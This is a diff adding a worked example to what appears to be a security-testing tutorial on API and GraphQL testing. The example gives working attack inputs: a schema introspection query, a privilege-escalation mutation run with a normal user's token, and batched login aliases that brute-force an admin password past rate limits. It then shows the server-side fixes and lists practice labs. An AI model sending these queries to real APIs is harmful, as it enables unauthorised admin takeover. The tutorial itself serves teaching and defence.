@@ -132,6 +132,72 @@ Practical REST/API testing steps: get the spec (OpenAPI/Swagger) or reconstruct 
 
 ---
 
+## Worked Example: Introspection + Batching → Admin Takeover
+
+**1. Introspection** hands over the schema, including a mutation the UI never shows:
+
+```bash
+curl -s https://api.example.com/graphql -H 'Content-Type: application/json' \
+  -d '{"query":"{ __schema { mutationType { fields { name } } } }"}' | jq
+# ... "promoteToAdmin" ...   <- a privileged mutation, discovered for free
+```
+
+**2. BFLA** — call that privileged mutation with a **normal** user's token (no field-level authorization):
+
+```graphql
+mutation { promoteToAdmin(userId: "me") { id role } }
+```
+
+```json
+{ "data": { "promoteToAdmin": { "id": "1337", "role": "ADMIN" } } }
+```
+
+**3. Batching** defeats rate limiting on sensitive operations, aliases run many logins in **one** HTTP request, so a per-request throttle never fires:
+
+```graphql
+{
+  a: login(user:"admin", pass:"Spring2024!") { token }
+  b: login(user:"admin", pass:"Summer2024!") { token }
+  c: login(user:"admin", pass:"Autumn2024!") { token }
+  # ...hundreds more aliases in a single request
+}
+```
+
+**Fixed** — three independent controls, each of which would have stopped the chain:
+
+```javascript
+const server = new ApolloServer({
+  schema,
+  introspection: process.env.NODE_ENV !== 'production',   // 1. off in prod
+  validationRules: [depthLimit(7), createComplexityLimitRule(1000)],  // 2. DoS limits
+  plugins: [noBatchedMutations()],   // 3. disallow batching on sensitive ops
+});
+
+// every resolver enforces object- AND function-level authorization
+const resolvers = {
+  Mutation: {
+    promoteToAdmin: (parent, args, ctx) => {
+      if (!ctx.user?.isAdmin) throw new ForbiddenError('not allowed');  // the real fix
+      return users.promote(args.userId);
+    },
+  },
+};
+```
+
+> **Why GraphQL needs its own attention.** One endpoint, a self-describing schema and request batching mean the usual perimeter assumptions (per-URL rate limits, "hidden" admin routes) quietly stop holding. The underlying bugs are still the familiar ones, BOLA/BFLA from [Part 6](/posts/owasp-wstg-part-6-authorization/) and injection from [Part 8](/posts/owasp-wstg-part-8-input-validation/), but GraphQL hands the attacker a map and a megaphone.
+{: .prompt-tip }
+
+---
+
+## Hands-on Practice
+
+* **PortSwigger Academy** — the [GraphQL API vulnerabilities](https://portswigger.net/web-security/graphql) labs cover introspection, suggestions, BOLA and brute-force via aliases.
+* **Damn Vulnerable GraphQL Application (DVGA)** — a deliberately vulnerable GraphQL target for every test here.
+* **Burp InQL** / **GraphQL Voyager** — explore and attack a schema interactively.
+* For REST APIs, import an OpenAPI/Swagger spec into **Postman** or Burp and drive the API Security Top 10 against two accounts.
+
+---
+
 ## Checklist: API Testing
 
 | Area | Test | Key tools |
@@ -167,3 +233,10 @@ Then report findings with their WSTG IDs and fixes, as covered in [Part 1](/post
 * [OWASP GraphQL Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/GraphQL_Cheat_Sheet.html)
 * [InQL - Burp GraphQL extension](https://github.com/doyensec/inql)
 * [graphql-constraint-directive](https://github.com/confuser/graphql-constraint-directive)
+
+### Further reading & labs
+
+* [Damn Vulnerable GraphQL Application (DVGA)](https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application) · [GraphQL Voyager](https://github.com/graphql-kit/graphql-voyager).
+* [OWASP crAPI](https://github.com/OWASP/crAPI) — a deliberately vulnerable REST API for practising the API Top 10.
+* **Hacking APIs** (Corey Ball) — the practical book-length treatment of API testing.
+* [PortSwigger: API testing](https://portswigger.net/web-security/api-testing) and [GraphQL](https://portswigger.net/web-security/graphql).
